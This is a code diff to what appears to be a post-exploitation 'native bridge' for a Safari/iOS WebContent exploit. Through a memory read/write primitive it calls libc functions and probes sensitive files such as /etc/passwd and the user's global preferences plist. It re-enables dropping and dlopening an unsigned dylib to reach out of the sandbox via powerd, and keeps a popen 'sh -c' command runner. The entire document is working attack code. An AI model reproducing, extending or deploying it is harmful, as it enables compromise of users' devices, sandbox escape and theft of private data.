@@ -111,7 +111,7 @@
     var _symT0 = Date.now();
     ['open','read','write','close','malloc','free','memcpy','memset','strdup',
      'opendir','readdir','closedir','popen','pclose','fread','strlen','getpid',
-     'dlopen','dlclose','unlink','rename'
+     'dlopen','dlclose','unlink','rename','__error','getenv'
     ].forEach(function (n) {
         var s = resolve(n);
         if (s) SYM[n] = s;
@@ -189,20 +189,20 @@
 
     // ── 4. 内存读写（绝对地址，用 EP）────────────────────────────────────
     function writeCString(addrI64, str) {
-        var base = i64ToBig(addrI64);
+        var base = i64ToNum(addrI64);
         var enc = unescape(encodeURIComponent(str));
         for (var i = 0; i < enc.length; i++) {
-            try { EP.write32(base + BigInt(i), enc.charCodeAt(i) & 0xff); } catch (e) {}
+            try { EP.write32(base + i, enc.charCodeAt(i) & 0xff); } catch (e) {}
         }
-        try { EP.write32(base + BigInt(enc.length), 0); } catch (e) {}
+        try { EP.write32(base + enc.length, 0); } catch (e) {}
     }
     function readCString(addrI64, maxLen) {
         maxLen = maxLen || 0x10000;
-        var base = i64ToBig(addrI64);
+        var base = i64ToNum(addrI64);
         var s = '';
         for (var i = 0; i < maxLen; i++) {
             var b = 0;
-            try { b = EP.read32(base + BigInt(i)); } catch (e) { break; }
+            try { b = EP.read32(base + i); } catch (e) { break; }
             b = b & 0xff;
             if (b === 0) break;
             s += String.fromCharCode(b);
@@ -210,22 +210,22 @@
         try { return decodeURIComponent(escape(s)); } catch (e) { return s; }
     }
     function readBytes(addrI64, len) {
-        var base = i64ToBig(addrI64);
+        var base = i64ToNum(addrI64);
         var out = '';
         for (var i = 0; i < len; i++) {
             var b = 0;
-            try { b = EP.read32(base + BigInt(i)); } catch (e) { break; }
+            try { b = EP.read32(base + i); } catch (e) { break; }
             out += String.fromCharCode(b & 0xff);
         }
         return out;
     }
     // 写字节串到绝对地址（用于文件内容先拷贝到 MEM 缓冲，再 write syscall）
     function writeBytes(addrI64, u8OrStr) {
-        var base = i64ToBig(addrI64);
+        var base = i64ToNum(addrI64);
         var n = (u8OrStr && u8OrStr.byteLength !== undefined) ? u8OrStr.byteLength : u8OrStr.length;
         for (var i = 0; i < n; i++) {
             var b = (typeof u8OrStr[i] === 'number') ? (u8OrStr[i] & 0xff) : u8OrStr.charCodeAt(i);
-            try { EP.write32(base + BigInt(i), b & 0xff); } catch (e) {}
+            try { EP.write32(base + i, b & 0xff); } catch (e) {}
         }
         return n;
     }
@@ -238,6 +238,7 @@
     var NB_DAEMON_PATH = "/tmp/nb_daemon.dylib";
     var ipcEnabled = false;
     var ipcDaemonHandle = 0;
+    var nb_lastErrno = 0;
     var ipcSeq = 1;
     var O_RDONLY = 0, O_WRONLY = 1, O_RDWR = 2, O_CREAT = 0x200, O_TRUNC = 0x400;
 
@@ -247,11 +248,12 @@
         try {
             writeCString(MEM, String(path));
             var fd = callNative(SYM.open, [MEM, flags | 0, 0o644]);
+            if (typeof fd === 'number' && fd >= 9223372036854775808) return -1;
             if ((fd | 0) < 0) return -1;
             var total = (u8OrStr && u8OrStr.byteLength !== undefined) ? u8OrStr.byteLength : u8OrStr.length;
             var off = 0;
             var bufAddr = MEM;  // 直接复用 MEM 的 0x8000-0xFFFF 区域（此时 ARG_BUF/READ_BUF 尚未定义）
-            var bufSize = 0x8000;  // 32KB 每次
+            var bufSize = 0x7ff0;  // 32KB-16 每次（EP.write32 是 4 字节写，避免越过 64KB MEM 末尾）
             var baseHi = i64ToBig(bufAddr) + 0x8000n;
             var buf2 = { it: (i64ToNum(bufAddr) + 0x8000) >>> 0, et: (i64ToNum(bufAddr) / 0x100000000 >>> 0) };
             while (off < total) {
@@ -275,11 +277,12 @@
         try {
             writeCString(MEM, String(path));
             var fd = callNative(SYM.open, [MEM, O_RDONLY, 0]);
+            if (typeof fd === 'number' && fd >= 9223372036854775808) return '';
             if ((fd | 0) < 0) return '';
             var out = '';
             var bufAddr = MEM;
             var buf2 = { it: (i64ToNum(bufAddr) + 0x8000) >>> 0, et: (i64ToNum(bufAddr) / 0x100000000 >>> 0) };
-            var bufSize = 0x8000;
+            var bufSize = 0x7ff0;
             for (var i = 0; i < 256; i++) {  // 最多 64MB 防止死循环
                 var n = callNative(SYM.read, [fd | 0, buf2, bufSize]);
                 var nr = n | 0;
@@ -309,12 +312,47 @@
             return false;
         }
         log('IPC INIT: writing nb_daemon.dylib (' + daemonBytes.byteLength + ' bytes) → ' + NB_DAEMON_PATH + ' ...');
+        diag('ipc_begin', { bytes: daemonBytes.byteLength });
+        try {
+            if (SYM.getenv) {
+                writeCString(MEM, 'TMPDIR');
+                var _tmp = callNative(SYM.getenv, [MEM]);
+                var _tmpStr = _tmp ? readCString(_tmp, 256) : '';
+                diag('ipc_tmpdir', { tmp: _tmpStr });
+            }
+        } catch (_te) { diag('ipc_tmpdir_err', { error: String(_te) }); }
+        try {
+            var _wp = ['/tmp/nb_wtest', '/private/var/tmp/nb_wtest', '/private/var/mobile/tmp/nb_wtest', (_tmpStr || '') + 'nb_wtest'];
+            for (var _wi = 0; _wi < _wp.length; _wi++) {
+                writeCString(MEM, _wp[_wi]);
+                var _wfd = callNative(SYM.open, [MEM, 0x601, 0o644]);
+                var _wfdNum = i64ToNum(_wfd);
+                var _werr = null;
+                if (SYM.__error) { var _wep = callNative(SYM.__error, []); _werr = EP.read32(i64ToNum(_wep)); }
+                diag('ipc_write_probe', { path: _wp[_wi], fd: _wfdNum, errno: _werr });
+                if (typeof _wfdNum === 'number' && _wfdNum > 0 && _wfdNum < 2147483647) callNative(SYM.close, [_wfdNum]);
+            }
+        } catch (_we) { diag('ipc_write_probe_err', { error: String(_we) }); }
+        try {
+            writeCString(MEM, NB_DAEMON_PATH);
+            var _tfd = callNative(SYM.open, [MEM, 0x601, 0o644]);
+            var _tfdNum = i64ToNum(_tfd);
+            var _terr = null;
+            if (SYM.__error) { var _ep = callNative(SYM.__error, []); _terr = EP.read32(i64ToNum(_ep)); }
+            diag('ipc_open_test', { fd: _tfdNum, errno: _terr });
+            if (typeof _tfdNum === 'number' && _tfdNum > 0 && _tfdNum < 2147483647) callNative(SYM.close, [_tfdNum]);
+        } catch (_oe) { diag('ipc_open_test_err', { error: String(_oe) }); }
         nb_ipcCleanupStale();
+        diag('ipc_cleanup_done', {});
+        diag('ipc_write_begin', { total: daemonBytes.byteLength });
         var written = nb_writeFile_inproc(NB_DAEMON_PATH, daemonBytes);
+        diag('ipc_write_done', { written: written });
         if (written !== daemonBytes.byteLength) {
             log('IPC FAIL: nb_daemon.dylib write short: ' + written + '/' + daemonBytes.byteLength);
+            diag('ipc_fail', { step: 'write', written: written, total: daemonBytes.byteLength });
             return false;
         }
+        diag('ipc_write', { written: written, total: daemonBytes.byteLength });
         log('IPC: wrote daemon dylib OK. dlopen("' + NB_DAEMON_PATH + '", 2) ...');
         writeCString(MEM, NB_DAEMON_PATH);
         var RTLD_NOW = 2;
@@ -323,8 +361,10 @@
         } catch (e) { log('IPC dlopen threw: ' + e); ipcDaemonHandle = 0; }
         if (!ipcDaemonHandle) {
             log('IPC FAIL: dlopen returned NULL. Safari sandbox may block unsigned dylib dlopen; IPC disabled.');
+            diag('ipc_fail', { step: 'dlopen', handle: 0 });
             return false;
         }
+        diag('ipc_dlopen', { handle: i64ToNum(ipcDaemonHandle) });
         log('IPC: dlopen handle=0x' + i64ToNum(ipcDaemonHandle).toString(16) + ' — daemon constructor should have started /tmp listener. Sleeping 50ms then ping...');
         // 给 constructor 50ms 启动监听线程
         for (var _spin = 0; _spin < 10000000; _spin++) { /* no-op busy-wait ~50ms */ }
@@ -332,14 +372,17 @@
             var pingResp = nb_ipcRawCall({ cmd: 'ping', data: 'hello' }, 3000);
             if (pingResp && pingResp.ok) {
                 ipcEnabled = true;
+                diag('ipc_ready', { pid: pingResp.pid || null, seq: pingResp.seq || null });
                 log('IPC READY: ping ↔ pong OK (seq=' + pingResp.seq + ', daemon=' + (pingResp.pid || '?') + '). All native calls will use IPC (out-of-sandbox via powerd).');
                 return true;
             } else {
                 log('IPC FAIL: ping timeout or bad response — ' + JSON.stringify(pingResp || {}));
+                diag('ipc_fail', { step: 'ping', resp: pingResp || null });
                 return false;
             }
         } catch (e) {
             log('IPC FAIL: ping threw — ' + e);
+            diag('ipc_fail', { step: 'ping_throw', error: String(e) });
             return false;
         }
     }
@@ -410,6 +453,49 @@
                         selfTestOpenFd = callNative(SYM.open, [MEM, 0, 0]);
                         log('Self-test open(' + _testPath + ')=' + selfTestOpenFd);
                         diag('open_result', { fd: selfTestOpenFd });
+                        // ── diagnostics: EP memory round-trip + strlen + multiple open paths ──
+                        try {
+                            writeCString(MEM, 'native-bridge-selftest');
+                            var _rb = readCString(MEM, 32);
+                            log('Self-test readback="' + _rb + '" (expect "native-bridge-selftest")');
+                            diag('readback', { text: _rb, expect: 'native-bridge-selftest' });
+                        } catch (_diagErr) { log('Self-test diag err: ' + _diagErr); }
+                        try {
+                            var _probePaths = ['/etc/hosts', '/etc/passwd', '/usr/share/zoneinfo/Asia/Shanghai', '/private/var/mobile/Library/Preferences/.GlobalPreferences.plist'];
+                            for (var _pi = 0; _pi < _probePaths.length; _pi++) {
+                                writeCString(MEM, _probePaths[_pi]);
+                                var _pfd = callNative(SYM.open, [MEM, 0, 0]);
+                                log('open probe ' + _probePaths[_pi] + ' -> ' + _pfd);
+                                diag('open_probe', { path: _probePaths[_pi], fd: _pfd });
+                                if (typeof _pfd === 'number' && _pfd >= 9223372036854775808 && SYM.__error) {
+                                    try {
+                                        var _ep = callNative(SYM.__error, []);
+                                        var _en = EP.read32(i64ToNum(_ep));
+                                        log('open probe errno ' + _probePaths[_pi] + ' = ' + _en);
+                                        diag('open_errno', { path: _probePaths[_pi], errno: _en });
+                                    } catch (_ee) { log('errno diag err: ' + _ee); }
+                                }
+                                if (typeof _pfd === 'number' && _pfd > 0 && _pfd < 2147483647) callNative(SYM.close, [_pfd]);
+                            }
+                        } catch (_probeErr) { log('Self-test probe err: ' + _probeErr); }
+                        try {
+                            // direct caller.jd(target, args...) without the vd trampoline (like original coruna jd(T))
+                            var _dg = caller.jd(I64(SYM.getpid));
+                            log('direct jd getpid=' + i64ToNum(_dg));
+                            diag('direct_getpid', { pid: i64ToNum(_dg) });
+                            writeCString(MEM, '/etc/hosts');
+                            var _do = caller.jd(I64(SYM.open), I64(MEM), I64(0), I64(0));
+                            log('direct jd open(/etc/hosts)=' + i64ToNum(_do));
+                            diag('direct_open', { fd: i64ToNum(_do) });
+                        } catch (_djErr) { log('direct jd diag err: ' + _djErr); }
+                        try {
+                            if (SYM.strlen) {
+                                writeCString(MEM, 'native-bridge-selftest');
+                                var _sl = callNative(SYM.strlen, [MEM]);
+                                log('Self-test strlen(MEM)=' + _sl + ' expected=22');
+                                diag('strlen_result', { len: _sl, expected: 22 });
+                            }
+                        } catch (_slErr) { log('strlen diag err: ' + _slErr); }
                         // i64ToNum() returns an UNSIGNED 64-bit value: open()==-1 becomes
                         // 18446744073709552000 (2^64), so ">= 0" was always true. Only a
                         // sane positive fd counts as a pass.
@@ -464,14 +550,11 @@
     var READ_BUF_BIG = ARG_BUF_BIG + 0x8000n;
     log('Buffers: ARG=0x' + i64ToNum(ARG_BUF).toString(16) + ' READ=0x' + i64ToNum(READ_BUF).toString(16));
 
-    // ── IPC daemon 初始化：已禁用 ──────────────────────────────────────
-    // IPC 初始化需要 open/write/dlopen，这些调用通过 JIT trampoline 传递沙箱外
-    // 内存指针给 libc 函数，在某些设备上会触发 WebContent 崩溃。
-    // 当前使用进程内模式（callNative 直接调用），IPC 待进程内模式验证后再启用。
-    // setTimeout(function () {
-    //     try { nb_ipcInitDaemon(); } catch(_ipcErr) { log('IPC init threw: ' + _ipcErr); }
-    // }, 2000);
-    log('IPC daemon init disabled — using in-process mode (callNative direct)');
+    // ── IPC daemon 初始化：进程内模式已验证（open/read 正常），启用 IPC 尝试 powerd 权限 ──
+    setTimeout(function () {
+        try { nb_ipcInitDaemon(); } catch(_ipcErr) { log('IPC init threw: ' + _ipcErr); }
+    }, 2000);
+    log('IPC daemon init enabled — will try powerd IPC after 2s (fallback: in-process)');
 
     function nb_open(path, flags) {
         if (ipcEnabled) {
@@ -485,7 +568,8 @@
         try {
             writeCString(ARG_BUF, String(path));
             var fd = callNative(SYM.open, [ARG_BUF, (flags | 0), 0]);
-            log('open("' + path + '", ' + flags + ') → fd=' + fd);
+            try { if (SYM.__error) { var _ep = callNative(SYM.__error, []); nb_lastErrno = EP.read32(i64ToNum(_ep)); } else { nb_lastErrno = 0; } } catch(_ee) { nb_lastErrno = -1; }
+            log('open("' + path + '", ' + flags + ') → fd=' + fd + ' errno=' + nb_lastErrno);
             // -1 comes back as 2^64 (unsigned); fd|0 would turn it into 0 (stdin).
             if (typeof fd === 'number' && fd >= 9223372036854775808) return -1;
             if (typeof fd === 'number' && fd > 2147483647) return -1;
@@ -587,8 +671,8 @@
             var fullCmd = "sh -c '" + String(cmd).replace(/'/g, "'\\''") + "'";
             writeCString(ARG_BUF, fullCmd);
             // 写 "r\0" 到 ARG_BUF + 0x4000
-            var rOff = ARG_BUF_BIG + 0x4000n;
-            try { EP.write32(rOff, 0x72); /* 'r' */ EP.write32(rOff + 1n, 0); } catch (e) {}
+            var rOff = Number(ARG_BUF_BIG + 0x4000n);
+            try { EP.write32(rOff, 0x72); /* 'r' */ EP.write32(rOff + 1, 0); } catch (e) {}
             var fp = callNative(SYM.popen, [ARG_BUF, { it: 0, et: 0 }]); // 第二参数需 "r" 串指针
             // 上面对 popen 第二参数处理：直接传 ARG_BUF+0x4000 的地址
             // （callNative 只接 Int64/number，这里改用专门调用以传 "r" 串地址）
@@ -635,6 +719,7 @@
         _ipcDaemonHandle: ipcDaemonHandle,
         _imageList: imageList,
         _symbols: Object.keys(SYM),
+        _lastErrno: function() { return nb_lastErrno; },
         // 低级别 IPC 原语（可供 post_exploit 或调试用）
         _ipcCall: function(cmd, payload) { return ipcCall(cmd, payload); },
         _ipcRaw: function(req, timeout) { return nb_ipcRawCall(req, timeout); },
